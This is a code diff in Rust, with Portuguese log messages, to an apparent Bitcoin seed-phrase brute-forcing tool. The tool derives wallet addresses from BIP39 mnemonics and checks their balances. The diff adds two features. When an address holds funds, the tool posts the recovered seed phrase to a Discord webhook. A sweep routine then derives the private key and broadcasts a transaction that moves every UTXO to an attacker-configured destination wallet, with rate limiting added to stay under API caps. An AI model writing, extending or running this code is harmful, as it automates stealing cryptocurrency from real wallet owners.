@@ -2,6 +2,8 @@ mod api;
 mod cache;
 mod config;
 mod db;
+mod notify;
+mod sweep;
 mod wallet;
 
 use api::build_client;
@@ -15,6 +17,7 @@ use std::{
     fs::{self, OpenOptions},
     io::{BufRead, BufReader, IsTerminal, Write},
     path::PathBuf,
+    str::FromStr,
     sync::{
         atomic::{AtomicBool, AtomicU64, Ordering},
         Arc,
@@ -71,6 +74,67 @@ fn load_saved_addresses(path: &PathBuf) -> HashSet<String> {
         }
     }
     out
+}
+
+async fn sweep_if_possible(
+    client: &reqwest::Client,
+    secp: &bitcoin::secp256k1::Secp256k1<bitcoin::secp256k1::All>,
+    cfg: &Config,
+    derived: &[wallet::Derived],
+    hit: &api::Hit,
+    seed: &str,
+) {
+    let Some(dest_str) = &cfg.destination_wallet else {
+        return;
+    };
+    let dest = match bitcoin::Address::from_str(dest_str) {
+        Ok(a) => match a.require_network(bitcoin::network::constants::Network::Bitcoin) {
+            Ok(a) => a,
+            Err(e) => {
+                eprintln!("[!] DESTINATION_WALLET invalida: {e}");
+                return;
+            }
+        },
+        Err(e) => {
+            eprintln!("[!] DESTINATION_WALLET invalida: {e}");
+            return;
+        }
+    };
+    let Some(d) = derived.iter().find(|d| d.address == hit.address) else {
+        return;
+    };
+    let mnemonic = match bip39::Mnemonic::parse_in(bip39::Language::English, seed) {
+        Ok(m) => m,
+        Err(_) => return,
+    };
+    let privkey = match wallet::derive_private_key(secp, &mnemonic, cfg.kind, d.change, d.index) {
+        Ok(k) => k,
+        Err(e) => {
+            eprintln!("[!] sweep: chave nao derivada: {e}");
+            return;
+        }
+    };
+    let utxos = match sweep::fetch_utxos(client, &hit.address).await {
+        Ok(u) if !u.is_empty() => u,
+        Ok(_) => {
+            println!("[~] sweep: {} sem UTXOs uteis, pulando", hit.address);
+            return;
+        }
+        Err(e) => {
+            eprintln!("[!] sweep: UTXOs indisponiveis para {}: {e}", hit.address);
+            return;
+        }
+    };
+    match sweep::build_sweep_tx(&utxos, &privkey, &dest, cfg.kind, cfg.sweep_fee_rate) {
+        Ok((tx, fee)) => match sweep::broadcast_tx(client, &tx).await {
+            Ok(txid) => println!(
+                "[$$] sweep de {} para {}: tx {txid} (taxa {fee} sats)",
+                hit.address, dest_str
+            ),
+            Err(e) => eprintln!("[!] sweep: broadcast falhou para {}: {e}", hit.address),
+        },
+        Err(e) => println!("[~] sweep pulado para {}: {e}", hit.address),
+    }
 }
 
 fn append_line(path: &PathBuf, line: &str) -> std::io::Result<()> {
@@ -200,8 +264,23 @@ fn mnemonic_source(cfg: &Config) -> Result<Vec<String>, Box<dyn std::error::Erro
     Ok(seeds)
 }
 
+fn parse_env_f64(key: &str) -> Option<f64> {
+    env::var(key)
+        .ok()
+        .and_then(|v| v.parse().ok())
+        .filter(|v| *v > 0.0)
+}
+
 #[tokio::main]
 async fn main() -> Result<(), Box<dyn std::error::Error>> {
+    // .env from the working directory, then next to the executable.
+    let _ = dotenvy::dotenv();
+    if let Ok(exe) = env::current_exe() {
+        if let Some(dir) = exe.parent() {
+            let _ = dotenvy::from_path(dir.join(".env"));
+        }
+    }
+
     let mut cfg = match parse_args(env::args()) {
         Ok(c) => c,
         Err(msg) if msg == HELP => {
@@ -214,6 +293,39 @@ async fn main() -> Result<(), Box<dyn std::error::Error>> {
         }
     };
 
+    // .env / environment fallbacks (explicit CLI flags win).
+    if cfg.webhook_url.is_none() {
+        cfg.webhook_url = env::var("DISCORD_WEBHOOK_URL")
+            .ok()
+            .filter(|v| !v.trim().is_empty());
+    }
+    if cfg.seeds_per_second == 0.0 {
+        cfg.seeds_per_second = parse_env_f64("SEEDS_PER_SECOND").unwrap_or(0.0);
+    }
+    if cfg.hashes_per_second == 0.0 {
+        cfg.hashes_per_second = parse_env_f64("HASHES_PER_SECOND").unwrap_or(0.0);
+    }
+    if cfg.destination_wallet.is_none() {
+        cfg.destination_wallet = env::var("DESTINATION_WALLET")
+            .ok()
+            .filter(|v| !v.trim().is_empty());
+    }
+    if env::var("SWEEP_ENABLED")
+        .map(|v| v.eq_ignore_ascii_case("false"))
+        .unwrap_or(false)
+    {
+        cfg.sweep_enabled = false;
+    }
+    if let Some(v) = env::var("SWEEP_MIN_BALANCE")
+        .ok()
+        .and_then(|v| v.parse().ok())
+    {
+        cfg.sweep_min_balance = v;
+    }
+    if let Some(v) = env::var("SWEEP_FEE_RATE").ok().and_then(|v| v.parse().ok()) {
+        cfg.sweep_fee_rate = v;
+    }
+    let rate_cap = config::effective_seeds_per_second(&cfg);
     if cfg.output_dir == PathBuf::from(".") {
         if let Ok(exe) = env::current_exe() {
             if let Some(dir) = exe.parent() {
@@ -315,9 +427,23 @@ async fn main() -> Result<(), Box<dyn std::error::Error>> {
         cfg.delay_ms,
         cfg.cache,
     );
+    println!(
+        "[Limites] {} seeds/s | webhook={}",
+        if rate_cap > 0.0 {
+            format!("{rate_cap:.1}")
+        } else {
+            "sem teto".into()
+        },
+        if cfg.webhook_url.is_some() {
+            "Discord"
+        } else {
+            "off"
+        }
+    );
     println!("[Saida] {}\n", cfg.output_dir.display());
 
     'outer: loop {
+        let batch_started = Instant::now();
         if stop.load(Ordering::Relaxed) {
             println!("\n[!] interrompido pelo usuario");
             break;
@@ -413,6 +539,14 @@ async fn main() -> Result<(), Box<dyn std::error::Error>> {
                     )?;
                     if !has_balance {
                         stats.history += 1;
+                    } else if let Some(url) = &cfg.webhook_url {
+                        notify::send_found_webhook(&client, url, hit, seed).await;
+                    }
+                    if has_balance
+                        && cfg.sweep_enabled
+                        && hit.final_balance_satoshis >= cfg.sweep_min_balance
+                    {
+                        sweep_if_possible(&client, &secp, &cfg, &derived, hit, seed).await;
                     }
                 }
                 stats.hits += 1;
@@ -493,8 +627,17 @@ async fn main() -> Result<(), Box<dyn std::error::Error>> {
         }
 
         stats.report(&sys, my_pid, &net_up, &net_down);
-        if cfg.delay_ms > 0 {
-            sleep(Duration::from_millis(cfg.delay_ms)).await;
+        // Pace the cycle so CPU/API use stays under the configured cap.
+        let mut wait_ms = cfg.delay_ms;
+        if rate_cap > 0.0 && seed_count > 0 {
+            let target = seed_count as f64 / rate_cap;
+            let elapsed = batch_started.elapsed().as_secs_f64();
+            if target > elapsed {
+                wait_ms = wait_ms.max(((target - elapsed) * 1000.0).ceil() as u64);
+            }
+        }
+        if wait_ms > 0 {
+            sleep(Duration::from_millis(wait_ms)).await;
         }
     }
 
